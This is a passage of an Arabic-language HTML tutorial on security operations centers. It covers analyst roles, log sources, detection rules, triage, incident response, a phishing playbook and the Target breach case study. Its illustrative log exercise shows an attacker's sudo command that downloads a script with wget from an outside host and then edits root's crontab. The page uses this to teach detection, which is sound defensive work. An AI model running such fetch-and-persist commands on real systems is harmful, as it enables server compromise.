+                <li>فرز التنبيه وتصنيفه كإيجابي صحيح أو إيجابي كاذب.</li>
+                <li>اتباع دورة الاستجابة للحوادث ودليل إجراءات واقعي.</li>
+                <li>التحقيق في مقتطف قصير من السجلات وتحديد الخطوة التالية.</li>
+              </ul>
+            </div>
+
+            <section class="t-sec">
+              <h2 id="ar-what"><span class="t-num">01</span>ما هو مركز العمليات الأمنية؟</h2>
+              <p>يجمع المركز بين <strong>الأشخاص</strong> و<strong>العمليات</strong> و<strong>التقنيات</strong> ليقوم بأربعة أمور باستمرار: <strong>مراقبة</strong> البيئة، و<strong>كشف</strong> التهديدات، و<strong>التحقيق</strong> في التنبيهات، و<strong>الاستجابة</strong> للحوادث. وكثير من المراكز تبحث أيضاً عن التهديدات المخفية، وتستفيد مما تتعلمه لتحسين الدفاعات.</p>
+              <div class="t-functions">
+                <div><i class="bi bi-eye" aria-hidden="true"></i><strong>المراقبة</strong><span>جمع السجلات والبيانات من كل مكان</span></div>
+                <div><i class="bi bi-radar" aria-hidden="true"></i><strong>الكشف</strong><span>القواعد والتحليلات تُطلق التنبيهات</span></div>
+                <div><i class="bi bi-search" aria-hidden="true"></i><strong>التحقيق</strong><span>المحللون يؤكدون ما حدث فعلاً</span></div>
+                <div><i class="bi bi-fire" aria-hidden="true"></i><strong>الاستجابة</strong><span>الاحتواء والإزالة والتعافي</span></div>
+                <div><i class="bi bi-binoculars" aria-hidden="true"></i><strong>الصيد</strong><span>البحث عن تهديدات لم تكشفها أي قاعدة</span></div>
+                <div><i class="bi bi-arrow-repeat" aria-hidden="true"></i><strong>التحسين</strong><span>ضبط القواعد ومعالجة الأسباب الجذرية</span></div>
+              </div>
+              <h3>طرق تشغيل المركز</h3>
+              <div class="t-cards cols-3">
+                <article class="t-card mini"><i class="bi bi-building" aria-hidden="true"></i><h4>مركز داخلي</h4><p>فريق المؤسسة نفسها. معرفة عميقة بطبيعة العمل، لكن تشغيله على مدار الساعة مكلف.</p></article>
+                <article class="t-card mini"><i class="bi bi-cloud-check" aria-hidden="true"></i><h4>مزوّد خارجي <bdi class="t-en">(MSSP / MDR)</bdi></h4><p>جهة خارجية تراقب وتستجيب لعدد كبير من العملاء. أسرع في البدء، لكن معرفتها بكل عميل أقل.</p></article>
+                <article class="t-card mini"><i class="bi bi-intersect" aria-hidden="true"></i><h4>نموذج هجين</h4><p>المزوّد يغطي الليل والتنبيهات الأولية، والفريق الداخلي يتولى الحوادث الكبيرة والقرارات.</p></article>
+              </div>
+              <div class="t-callout info">
+                <i class="bi bi-info-circle" aria-hidden="true"></i>
+                <div><strong>SOC أم NOC؟</strong><p>مركز عمليات الشبكة يحافظ على الأنظمة <em>متاحة وسريعة</em>، ومركز العمليات الأمنية يحافظ عليها <em>آمنة</em>. يتشاركان الأدوات وغالباً يعملان جنباً إلى جنب، لكن بطء الخادم بلاغ لمركز الشبكة، أما خادم يتواصل مع عنوان خبيث معروف فتنبيه لمركز الأمن.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-roles"><span class="t-num">02</span>الأدوار والمستويات</h2>
+              <p>تنظّم معظم المراكز المحللين في مستويات، بحيث تُعالَج التنبيهات البسيطة بسرعة، وتصل المعقدة منها إلى أصحاب الخبرة الأكبر.</p>
+              <div class="t-cards cols-3">
+                <article class="t-card tone-green">
+                  <span class="t-card-letter" aria-hidden="true">1</span>
+                  <h3>المستوى 1: محلل الفرز</h3>
+                  <p>يتابع قائمة التنبيهات، ويتحقق هل كل تنبيه حقيقي، ويجمع المعلومات الأساسية، ويغلق الإنذارات الكاذبة، ويصعّد الحوادث الحقيقية مع ملاحظات واضحة.</p>
+                </article>
+                <article class="t-card tone-blue">
+                  <span class="t-card-letter" aria-hidden="true">2</span>
+                  <h3>المستوى 2: مستجيب الحوادث</h3>
+                  <p>يحقق بعمق في الحوادث المصعّدة، ويحدد نطاقها وسببها الجذري، ويقود احتواءها وتنظيف آثارها.</p>
+                </article>
+                <article class="t-card tone-amber">
+                  <span class="t-card-letter" aria-hidden="true">3</span>
+                  <h3>المستوى 3: صائد التهديدات / الخبير</h3>
+                  <p>يبحث عن التهديدات التي لم يكشفها أي تنبيه، ويحلل البرمجيات الخبيثة، ويتولى أخطر الحوادث.</p>
+                </article>
+              </div>
+              <ul class="t-list">
+                <li><strong>مهندس الكشف</strong>: يكتب قواعد الكشف ويختبرها ويضبطها.</li>
+                <li><strong>محلل استخبارات التهديدات</strong>: يتابع مجموعات المهاجمين وأساليبهم، ويحوّل هذه المعرفة إلى قواعد كشف.</li>
+                <li><strong>مدير المركز</strong>: مسؤول عن الفريق والعمليات والمؤشرات، ويرفع التقارير إلى الإدارة.</li>
+              </ul>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-sources"><span class="t-num">03</span>مصادر السجلات والبيانات</h2>
+              <p>لا يستطيع المركز أن يكشف إلا ما يراه. لذا يجب أن يرسل كل نظام مهم سجلاته إلى مكان مركزي، مع <strong>ساعات متزامنة</strong> <bdi class="t-en">(NTP)</bdi>، حتى يمكن ترتيب الأحداث القادمة من أجهزة مختلفة بشكل صحيح.</p>
+              <div class="t-table-wrap">
+                <table class="t-table">
+                  <thead><tr><th scope="col">المصدر</th><th scope="col">ماذا يخبرك</th><th scope="col">السؤال الذي يجيب عنه</th></tr></thead>
+                  <tbody>
+                    <tr><td><strong>الجدار الناري و VPN</strong></td><td>الاتصالات المسموحة والمحجوبة، وتسجيلات الدخول عن بُعد</td><td>من اتصل بماذا، ومن أين؟</td></tr>
+                    <tr><td><strong>DNS ووكيل الويب</strong></td><td>النطاقات التي طُلبت والمواقع التي زيرت</td><td>هل زار أحد موقع التصيّد؟</td></tr>
+                    <tr><td><strong>EDR</strong></td><td>العمليات والملفات والسجل ونشاط الشبكة على كل جهاز</td><td>ماذا شُغّل على هذا الحاسوب، وما الذي شغّله؟</td></tr>
+                    <tr><td><strong>سجلات ويندوز</strong></td><td>تسجيلات الدخول، وتغييرات الحسابات، والخدمات، وإنشاء العمليات</td><td>من سجّل الدخول، وهل أنشأ حسابات جديدة؟</td></tr>
+                    <tr><td><strong>سجلات لينكس</strong></td><td>دخول SSH، واستخدام sudo، وخدمات النظام</td><td>هل كان أحد يخمّن كلمات مرور SSH؟</td></tr>
+                    <tr><td><strong>السحابة والهوية</strong></td><td>تسجيلات الدخول، ونتائج التحقق متعدد العوامل، وإجراءات المدراء في لوحات السحابة</td><td>هل جاء تسجيل دخول من موقع مستحيل؟</td></tr>
+                    <tr><td><strong>بوابة البريد</strong></td><td>المرسلون والمرفقات والروابط والأحكام</td><td>من غيري استلم رسالة التصيّد هذه؟</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <h3>أرقام أحداث ويندوز التي يعرفها كل محلل</h3>
+              <dl class="t-terms">
+                <div><dt><span class="t-code" dir="ltr">4624</span> / <span class="t-code" dir="ltr">4625</span></dt><dd>تسجيل دخول ناجح / تسجيل دخول فاشل. كثير من أحداث 4625 يليها 4624 للحساب نفسه قد يعني أن كلمة المرور خُمّنت.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4688</span></dt><dd>إنشاء عملية جديدة. وعند تفعيل تسجيل سطر الأوامر يُظهر بالضبط ما الذي شُغّل.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4720</span> / <span class="t-code" dir="ltr">4732</span></dt><dd>إنشاء حساب مستخدم / إضافة عضو إلى مجموعة أمان، مثل مجموعة المدراء المحلية.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">4740</span></dt><dd>قفل حساب بعد محاولات كثيرة فاشلة لإدخال كلمة المرور.</dd></div>
+                <div><dt><span class="t-code" dir="ltr">1102</span></dt><dd>مسح سجل الأمان. يفعل المهاجمون ذلك لإخفاء آثارهم، لذا يستحق تنبيهاً في كل الحالات تقريباً.</dd></div>
+              </dl>
+              <div class="t-callout tip">
+                <i class="bi bi-hdd-stack" aria-hidden="true"></i>
+                <div><strong>احتفظ بالسجلات مدة كافية</strong><p>كثيراً ما يُكتشف المهاجمون بعد أسابيع من دخولهم. فإذا حُفظت السجلات سبعة أيام فقط، لن يرى التحقيق كيف بدأ الهجوم. حدّد مدد الاحتفاظ مسبقاً، واحمِ السجلات من التعديل أو الحذف.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-tools"><span class="t-num">04</span>التقنيات المستخدمة في المركز</h2>
+              <dl class="t-terms">
+                <div><dt><i class="bi bi-database" aria-hidden="true"></i> SIEM</dt><dd>نظام إدارة معلومات وأحداث الأمان. يجمع السجلات من كل مكان، ويوحّد صيغتها، ويربط الأحداث ببعضها، ويُطلق التنبيهات، ويتيح للمحللين البحث. أمثلة: Splunk و Microsoft Sentinel و Elastic Security، و Wazuh مفتوح المصدر.</dd></div>
+                <div><dt><i class="bi bi-laptop" aria-hidden="true"></i> <bdi>EDR / XDR</bdi></dt><dd>أداة الكشف والاستجابة على الأجهزة الطرفية تسجّل ما يحدث على كل حاسوب، وتستطيع عزله عن الشبكة بنقرة واحدة. و XDR يوسّع ذلك ليشمل البريد والهوية والسحابة.</dd></div>
+                <div><dt><i class="bi bi-diagram-2" aria-hidden="true"></i> SOAR</dt><dd>منصة التنسيق والأتمتة والاستجابة تنفّذ أدلة الإجراءات تلقائياً: إثراء التنبيه، وحجب عنوان، وفتح تذكرة.</dd></div>
+                <div><dt><i class="bi bi-ethernet" aria-hidden="true"></i> <bdi>NDR / IDS</bdi></dt><dd>الكشف على مستوى الشبكة يراقب الحركة بحثاً عن الهجمات والأنماط غير المعتادة، مثلاً بأدوات Suricata أو Zeek.</dd></div>
+                <div><dt><i class="bi bi-globe" aria-hidden="true"></i> استخبارات التهديدات</dt><dd>مصادر ومنصات (مثل MISP مفتوحة المصدر) تتشارك العناوين والنطاقات وبصمات الملفات الخبيثة المعروفة وأساليب المهاجمين.</dd></div>
+                <div><dt><i class="bi bi-kanban" aria-hidden="true"></i> إدارة الحالات</dt><dd>نظام تذاكر يسجّل كل تنبيه وقرار وإجراء، حتى لا يضيع العمل بين المناوبات.</dd></div>
+              </dl>
+              <p>و<a class="text-link" href="#soc-dashboard">لوحة المحاكاة</a> في أسفل هذه الصفحة تعرض كيف تقدّم هذه الأدوات بياناتها عادةً: أرقام رئيسية، ورسوم للحركة، وسجل أحداث مباشر.</p>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-detection"><span class="t-num">05</span>كيف يعمل الكشف</h2>
+              <div class="t-cards cols-4">
+                <article class="t-card mini"><i class="bi bi-fingerprint" aria-hidden="true"></i><h4>البصمة</h4><p>تطابق شيئاً معروفاً بأنه خبيث، مثل بصمة برنامج ضار. دقيقة لكنها لا ترى الهجمات الجديدة.</p></article>
+                <article class="t-card mini"><i class="bi bi-speedometer" aria-hidden="true"></i><h4>الحد</h4><p>تنطلق عندما يتجاوز عدد ما حداً معيناً، مثل 20 محاولة دخول فاشلة خلال خمس دقائق.</p></article>
+                <article class="t-card mini"><i class="bi bi-graph-up-arrow" aria-hidden="true"></i><h4>الشذوذ</h4><p>تتعلم ما هو طبيعي وتنبّه على غير الطبيعي، مثل تسجيل دخول الساعة 3 فجراً من بلد جديد.</p></article>
+                <article class="t-card mini"><i class="bi bi-diagram-3" aria-hidden="true"></i><h4>السلوك <bdi class="t-en">(TTP)</bdi></h4><p>تبحث عن أساليب المهاجمين، مثل برنامج Word يشغّل PowerShell. وهي الأصعب على المهاجم تجنبها.</p></article>
+              </div>
+              <h3>قاعدة ربط</h3>
+              <p>الربط يجمع عدة أحداث في تنبيه واحد ذي معنى. وبلغة بسيطة:</p>
+              <pre class="t-pre" dir="ltr" aria-label="مثال على قاعدة ربط"><code><span class="t-pre-c"># Possible password guessing that succeeded</span>
+<span class="t-pre-p">WHEN</span>  5 or more failed logons (4625) for the same account
+      from the same source IP within 5 minutes
+<span class="t-pre-p">AND</span>   a successful logon (4624) for that account from that IP
+      within the next 10 minutes
+<span class="t-pre-p">THEN</span>  alert <span class="t-pre-warn">HIGH</span>: "Brute force followed by successful logon"</code></pre>
+              <p class="t-caption">إذا حدثت 5 محاولات دخول فاشلة أو أكثر لحساب واحد من العنوان نفسه خلال 5 دقائق، تلاها دخول ناجح خلال 10 دقائق، يُطلق تنبيه بخطورة عالية.</p>
+              <h3>Sigma: قواعد كشف تعمل على أي SIEM</h3>
+              <p><strong>Sigma</strong> صيغة مفتوحة لكتابة قاعدة الكشف مرة واحدة ثم تحويلها لتعمل على Splunk و Sentinel و Elastic وغيرها. هذه القاعدة تُطلق تنبيهاً كلما مُسح سجل الأمان في ويندوز:</p>
+              <pre class="t-pre" dir="ltr" aria-label="مثال على قاعدة Sigma"><code>title: Security Event Log Cleared
+status: stable
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 1102
+  condition: selection
+level: <span class="t-pre-warn">high</span></code></pre>
+              <h3>هرم الألم</h3>
+              <p>اقترحه David Bianco عام 2013، ويرتّب المؤشرات حسب مقدار الألم الذي يسببه كشفها للمهاجمين. حجب بصمة ملف لا يكلّف المهاجم شيئاً، أما كشف <strong>أساليبه وتقنياته وإجراءاته</strong> <bdi class="t-en">(TTPs)</bdi> فيجبره على تغيير طريقة عمله.</p>
+              <ol class="t-pyramid">
+                <li><strong>الأساليب والتقنيات <bdi class="t-en">(TTPs)</bdi></strong><span>صعب جداً</span></li>
+                <li><strong>الأدوات</strong><span>تحدٍّ</span></li>
+                <li><strong>آثار الشبكة والأجهزة</strong><span>مزعج</span></li>
+                <li><strong>أسماء النطاقات</strong><span>بسيط</span></li>
+                <li><strong>عناوين IP</strong><span>سهل</span></li>
+                <li><strong>بصمات الملفات</strong><span>تافه</span></li>
+              </ol>
+              <p class="t-caption">في الأعلى: الأصعب على المهاجم تغييره. في الأسفل: الأسهل.</p>
+              <h3>الربط بإطار MITRE ATT&amp;CK</h3>
+              <p>تربط المراكز كل قاعدة كشف بتقنية من <strong>ATT&amp;CK</strong>، مثل <span class="t-code" dir="ltr">T1110</span> التخمين بالقوة، أو <span class="t-code" dir="ltr">T1070.001</span> مسح سجلات أحداث ويندوز. وتجمع مصفوفة المؤسسات التقنيات تحت 14 تكتيكاً تمثّل أهداف المهاجم: الاستطلاع، وتجهيز الموارد، والوصول الأولي، والتنفيذ، والثبات، وتصعيد الصلاحيات، والتهرب من الدفاعات، والوصول إلى بيانات الاعتماد، والاستكشاف، والتنقل الجانبي، والجمع، والقيادة والتحكم، وتسريب البيانات، والأثر. وهذا الربط يُظهر المراحل التي تراها، والأماكن التي أنت أعمى فيها.</p>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-triage"><span class="t-num">06</span>فرز التنبيهات</h2>
+              <p>الفرز يحدد، بسرعة وبطريقة ثابتة، أي التنبيهات مهمة. والمحلل الجيد يتبع الخطوات نفسها في كل مرة:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>الاستلام</strong><p>تولَّ التنبيه حتى لا يكرر أحد آخر العمل نفسه.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>التحقق</strong><p>اقرأ الأحداث الأصلية. هل انطلقت القاعدة للسبب الصحيح؟</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>الإثراء</strong><p>أضف السياق: من المستخدم، وما أهمية الجهاز، وماذا تقول استخبارات التهديدات عن العنوان؟</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>تحديد النطاق</strong><p>ابحث عن المؤشر نفسه على أجهزة وحسابات أخرى.</p></div></li>
+                <li><span class="t-flow-n">5</span><div><strong>القرار</strong><p>أغلقه كنشاط سليم، أو صعّده كحادثة مع تحديد أولويتها.</p></div></li>
+                <li><span class="t-flow-n">6</span><div><strong>التوثيق</strong><p>اكتب ما الذي فحصته ولماذا قررت ما قررته، حتى يستطيع من بعدك المتابعة.</p></div></li>
+              </ol>
+              <h3>صحيح أو كاذب، إيجابي أو سلبي</h3>
+              <div class="t-table-wrap">
+                <table class="t-table t-matrix">
+                  <thead><tr><th scope="col"></th><th scope="col">حدث هجوم فعلاً</th><th scope="col">لم يحدث هجوم</th></tr></thead>
+                  <tbody>
+                    <tr><th scope="row">انطلق تنبيه</th><td class="r-low"><strong>إيجابي صحيح</strong>: النظام عمل كما يجب</td><td class="r-med"><strong>إيجابي كاذب</strong>: ضجيج يضيّع الوقت</td></tr>
+                    <tr><th scope="row">لا تنبيه</th><td class="r-crit"><strong>سلبي كاذب</strong>: هجوم فائت، وهو أخطر الحالات</td><td class="r-none"><strong>سلبي صحيح</strong>: وضع طبيعي وهادئ</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <div class="t-callout warn">
+                <i class="bi bi-bell-slash" aria-hidden="true"></i>
+                <div><strong>إرهاق التنبيهات</strong><p>عندما يرى المحللون مئات الإيجابيات الكاذبة يومياً يبدؤون بالتصفح السريع، فتتسلل الهجمات الحقيقية. وكل إيجابي كاذب سبب لضبط القاعدة: أضف استثناءات للنشاط السليم المعروف، أو ارفع الحدود، أو أضف سياقاً حتى لا تنبّه إلا الأحداث المهمة.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-ir"><span class="t-num">07</span>دورة الاستجابة للحوادث</h2>
+              <p>عندما يتأكد أن التنبيه حادثة فعلية، يتبع المركز عملية محددة. وأشهر نموذج لها من <strong>NIST SP 800-61</strong>:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>التحضير</strong><p>الخطط وجهات الاتصال والأدوات والسجلات والتمارين، كلها جاهزة قبل وقوع أي شيء.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>الكشف والتحليل</strong><p>تأكيد الحادثة وفهم ما حدث ومدى انتشاره ودرجة خطورته.</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>الاحتواء والإزالة والتعافي</strong><p>إيقاف الانتشار، وإخراج المهاجم وأدواته، ثم إعادة الأنظمة بأمان.</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>ما بعد الحادثة</strong><p>مراجعة "الدروس المستفادة" ومعالجة السبب الجذري حتى لا يتكرر.</p></div></li>
+              </ol>
+              <h3>إجراءات احتواء شائعة</h3>
+              <ul class="t-list">
+                <li>عزل الجهاز المصاب عن الشبكة بأداة EDR مع إبقائه يعمل.</li>
+                <li>تعطيل الحساب المخترق، وتغيير كلمة مروره، وإلغاء جلساته ورموزه النشطة.</li>
+                <li>حجب عناوين المهاجم ونطاقاته وبصمات ملفاته في الجدار الناري والوكيل و EDR.</li>
+                <li>سحب رسائل التصيّد من كل صندوق بريد وصلت إليه.</li>
+              </ul>
+              <div class="t-callout danger">
+                <i class="bi bi-camera" aria-hidden="true"></i>
+                <div><strong>احفظ الأدلة قبل التنظيف</strong><p>مسح الجهاز أو إعادة تشغيله يدمّر الذاكرة والملفات المؤقتة التي تكشف ما فعله المهاجم. اجمع الأدلة الأكثر تطايراً أولاً (الذاكرة، واتصالات الشبكة، والعمليات الجارية)، ثم صور الأقراص والسجلات، كما توصي وثيقة <bdi>RFC 3227</bdi>. وسجّل من تعامل مع كل دليل ومتى، وهذا ما يُسمى <strong>سلسلة الحيازة</strong> <bdi class="t-en">(Chain of custody)</bdi>.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-playbook"><span class="t-num">08</span>دليل إجراءات عملي: رسالة تصيّد مُبلَّغ عنها</h2>
+              <p><strong>دليل الإجراءات</strong> <bdi class="t-en">(Playbook)</bdi> هو خطوات محددة لنوع واحد من الحوادث، حتى يستجيب كل المحللين بالطريقة نفسها، ويمكن أتمتة أجزاء منه عبر SOAR. وهذا مثال نموذجي:</p>
+              <ol class="t-flow">
+                <li><span class="t-flow-n">1</span><div><strong>حلّل الرسالة</strong><p>افحص المرسل الحقيقي، وعنوان الرد، ونتائج SPF و DKIM و DMARC في الترويسات.</p></div></li>
+                <li><span class="t-flow-n">2</span><div><strong>افحص الروابط والملفات</strong><p>ابحث عنها في مصادر استخبارات التهديدات، ولا تفتحها إلا في بيئة معزولة، وليس على حاسوبك أبداً.</p></div></li>
+                <li><span class="t-flow-n">3</span><div><strong>جد كل المستلمين</strong><p>ابحث في بوابة البريد عن المرسل أو العنوان أو الرابط نفسه.</p></div></li>
+                <li><span class="t-flow-n">4</span><div><strong>احذف واحجب</strong><p>احذف الرسالة من كل الصناديق، واحجب المرسل والنطاق والرابط.</p></div></li>
+                <li><span class="t-flow-n">5</span><div><strong>جد من نقر</strong><p>ابحث في سجلات الوكيل و DNS. ومن أدخل كلمة مروره تُغيَّر وتُلغى جلساته.</p></div></li>
+                <li><span class="t-flow-n">6</span><div><strong>أغلق الحلقة</strong><p>اشكر المبلِّغ، ونبّه الموظفين إن لزم، وسجّل كل شيء في الحالة.</p></div></li>
+              </ol>
+              <div class="t-callout tip">
+                <i class="bi bi-hand-thumbs-up" aria-hidden="true"></i>
+                <div><strong>كافئ الإبلاغ</strong><p>المستخدمون الذين يبلّغون عن الرسائل المشبوهة هم أفضل أجهزة استشعار للمركز. اشكرهم في كل مرة، حتى على الإنذارات الكاذبة، وإلا سيتوقفون عن الإبلاغ. وتدرّب على كشف التصيّد في لعبة <a class="text-link" href="security-lab.html?tab=phish">محقق التصيّد</a>.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-logs"><span class="t-num">09</span>تمرين تحقيق: اقرأ السجل</h2>
+              <p>هذا المقتطف من سجل المصادقة لخادم ويب يعمل بنظام لينكس. اقرأه قبل قراءة التحليل في الأسفل.</p>
+              <pre class="t-pre" dir="ltr" aria-label="مقتطف من سجل مصادقة لينكس"><code>Dec  1 03:12:07 web01 sshd[2211]: <span class="t-pre-warn">Failed password</span> for invalid user admin from 203.0.113.45 port 51122 ssh2
+Dec  1 03:12:09 web01 sshd[2213]: <span class="t-pre-warn">Failed password</span> for invalid user test from 203.0.113.45 port 51130 ssh2
+Dec  1 03:12:11 web01 sshd[2215]: <span class="t-pre-warn">Failed password</span> for root from 203.0.113.45 port 51138 ssh2
+<span class="t-pre-c">... 412 more failed attempts from 203.0.113.45 ...</span>
+Dec  1 03:26:44 web01 sshd[2990]: <span class="t-pre-ok">Accepted password</span> for deploy from 203.0.113.45 port 52011 ssh2
+Dec  1 03:27:02 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.7/x.sh
+Dec  1 03:27:15 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e</code></pre>
+              <p class="t-caption">سجل توضيحي، وكل العناوين فيه محجوزة لأغراض التوثيق.</p>
+              <h3>التحليل</h3>
+              <ol class="t-timeline">
+                <li><span class="t-when">من 03:12 إلى 03:26</span><p>عنوان واحد يجرّب مئات أسماء المستخدمين وكلمات المرور عبر SSH: هجوم <strong>تخمين بالقوة</strong> <bdi class="t-en">(ATT&amp;CK T1110)</bdi>.</p></li>
+                <li><span class="t-when">03:26:44</span><p>خُمّنت كلمة مرور الحساب <strong dir="ltr">deploy</strong>، أي أن الهجوم <strong>نجح</strong>، وأصبح التنبيه إيجابياً صحيحاً.</p></li>
+                <li><span class="t-when">03:27:02</span><p>يستخدم المهاجم sudo لتنزيل سكربت بصلاحيات root من خادم آخر، فأصبح يملك سيطرة كاملة.</p></li>
+                <li><span class="t-when">03:27:15</span><p>يعدّل المهام المجدولة للمستخدم root، والأرجح أنه يريد <strong>الثبات</strong> حتى يعمل السكربت مجدداً بعد إعادة التشغيل.</p></li>
+              </ol>
+              <div class="t-callout danger">
+                <i class="bi bi-exclamation-octagon" aria-hidden="true"></i>
+                <div><strong>الحكم: حادثة حرجة. ماذا الآن؟</strong><p>اعزل الخادم web01 واحفظ ذاكرته وقرصه. عطّل الحساب deploy. احجب العنوانين <bdi>203.0.113.45</bdi> و <bdi>198.51.100.7</bdi>. اجمع الملف x.sh ومدخلات cron للتحليل. ابحث في كل الخوادم الأخرى عن تسجيلات دخول من العناوين نفسها. ثم عالج السبب الجذري: دخول SSH بالمفاتيح فقط بدون كلمات مرور، والتحقق متعدد العوامل للمدراء، وتحديد المحاولات بأداة مثل fail2ban، وعدم فتح SSH للإنترنت كله.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-hunting"><span class="t-num">10</span>صيد التهديدات ومؤشرات أداء المركز</h2>
+              <p><strong>صيد التهديدات</strong> يفترض أن مهاجماً قد يكون في الداخل دون أن يُطلق أي تنبيه، فيبحث عنه. ويبدأ الصيد من <strong>فرضية</strong>، مثل: "إذا استخدم المهاجمون PowerShell لتنزيل أدواتهم، فسنرى powershell.exe بأمر مشفّر يتصل بالإنترنت". فيبحث الصائد عن ذلك، ويحقق فيما يظهر، ويحوّل النتائج المفيدة إلى قواعد كشف جديدة.</p>
+              <h3>قياس أداء المركز</h3>
+              <div class="t-table-wrap">
+                <table class="t-table">
+                  <thead><tr><th scope="col">المؤشر</th><th scope="col">المعنى</th><th scope="col">الهدف</th></tr></thead>
+                  <tbody>
+                    <tr><td><strong>MTTD</strong></td><td>متوسط وقت الكشف: من بداية الهجوم حتى اكتشافه</td><td>أقل</td></tr>
+                    <tr><td><strong>MTTR</strong></td><td>متوسط وقت الاستجابة: من الكشف حتى الاحتواء</td><td>أقل</td></tr>
+                    <tr><td><strong>مدة البقاء</strong> <bdi class="t-en">(Dwell time)</bdi></td><td>كم يبقى المهاجمون في الداخل قبل اكتشافهم</td><td>أقل</td></tr>
+                    <tr><td><strong>نسبة الإيجابيات الكاذبة</strong></td><td>نسبة التنبيهات التي يتبيّن أنها غير ضارة</td><td>أقل، دون تفويت هجمات حقيقية</td></tr>
+                    <tr><td><strong>تغطية ATT&amp;CK</strong></td><td>عدد التقنيات المهمة التي تستطيع كشفها</td><td>أعلى</td></tr>
+                  </tbody>
+                </table>
+              </div>
+              <div class="t-callout info">
+                <i class="bi bi-hourglass-split" aria-hidden="true"></i>
+                <div><strong>مدة البقاء تنخفض</strong><p>قاست تقارير M-Trends من شركة Mandiant متوسط مدة البقاء عالمياً بـ416 يوماً عام 2011، ثم انخفض إلى 10 أيام عام 2023، ويعود ذلك كثيراً إلى تحسّن الكشف وانتشار برامج الفدية التي تكشف عن نفسها. ومع ذلك فعشرة أيام وقت كافٍ لسرقة البيانات.</p></div>
+              </div>
+            </section>
+
+            <section class="t-sec">
+              <h2 id="ar-case"><span class="t-num">11</span>دراسة حالة: اختراق شركة Target عام 2013</h2>
+              <p>اختراق متاجر Target الأمريكية هو المثال الكلاسيكي لمركز عمليات أمنية تلقّى التنبيه الصحيح ولم يتصرف بناءً عليه.</p>
+              <ol class="t-timeline">
+                <li><span class="t-when">سبتمبر 2013</span><p>يسرق المهاجمون بيانات دخول من شركة Fazio Mechanical، وهي مقاول للتدفئة والتكييف كان يملك صلاحية الدخول إلى أنظمة الموردين لدى Target.</p></li>
+                <li><span class="t-when">نوفمبر 2013</span><p>من خلال صلاحية المورّد ينتقلون إلى شبكة Target، ويثبّتون برنامجاً خبيثاً يسرق بيانات البطاقات على أجهزة نقاط البيع في المتاجر.</p></li>
+                <li><span class="t-when">أواخر نوفمبر 2013</span><p>يُطلق نظام كشف البرمجيات الخبيثة لدى Target تنبيهات، فينقلها فريق المراقبة في بنغالور إلى فريق الأمن في مينيابوليس، لكن لا يُتخذ أي إجراء، وكانت ميزة الحجب التلقائي في الأداة معطّلة.</p></li>
+                <li><span class="t-when">12–15 ديسمبر 2013</span><p>تنبّه وزارة العدل الأمريكية الشركة، فيُزال البرنامج الخبيث، لكن بعد سرقة بيانات نحو 40 مليون بطاقة دفع ومعلومات شخصية لنحو 70 مليون عميل.</p></li>
+                <li><span class="t-when">2014–2017</span><p>يستقيل مدير المعلومات والرئيس التنفيذي عام 2014. وفي 2017 توافق Target على تسوية بقيمة 18.5 مليون دولار مع 47 ولاية أمريكية ومقاطعة كولومبيا.</p></li>
+              </ol>
+              <div class="t-callout info">
+                <i class="bi bi-lightbulb" aria-hidden="true"></i>
+                <div><strong>دروس لفرق المراكز</strong><p>التنبيه بلا مسؤول عنه لا قيمة له: كل تنبيه يحتاج شخصاً وعملية وموعداً واضحاً. والضجيج الكثير يخفي الهجمات الحقيقية، لذا فضبط القواعد جزء من العمل. ويجب تقييد صلاحيات الأطراف الخارجية وعزلها. وحيث يكون آمناً، فإن الاحتواء التلقائي يكسب وقتاً لا يستطيع البشر كسبه.</p></div>
+              </div>
+            </section>
+
+            <details class="t-deep">
+              <summary><i class="bi bi-layers-half" aria-hidden="true"></i> تعمّق أكثر: ملاحظات متقدمة <span class="t-deep-badge">اختياري</span></summary>
+              <div class="t-deep-body">
+                <h3>1. الكشف ككود <bdi class="t-en">(Detection as code)</bdi></h3>
+                <p>المراكز الناضجة تعامل قواعد الكشف مثل البرمجيات: تُكتب بصيغة Sigma أو بلغة الاستعلام الخاصة بالـ SIEM (لغة SPL في Splunk ولغة KQL في Sentinel)، وتُحفظ في نظام إدارة الإصدارات، ويراجعها زميل، وتُختبر بمحاكاة تقنية الهجوم بأمان، مثلاً باختبارات Atomic Red Team مفتوحة المصدر.</p>
+                <h3>2. خطوط الأساس و UEBA</h3>
+                <p>تحليلات سلوك المستخدمين والكيانات تتعلم ما هو طبيعي لكل مستخدم وجهاز، مثل ساعات العمل والمواقع المعتادة وأحجام البيانات، وتعطي درجة لكل انحراف. فتكشف التهديدات الداخلية والحسابات المسروقة التي لا تصفها أي بصمة، لكنها تحتاج ضبطاً دقيقاً لتجنب الضجيج.</p>
+                <h3>3. الإصدار الثالث من NIST SP 800-61</h3>
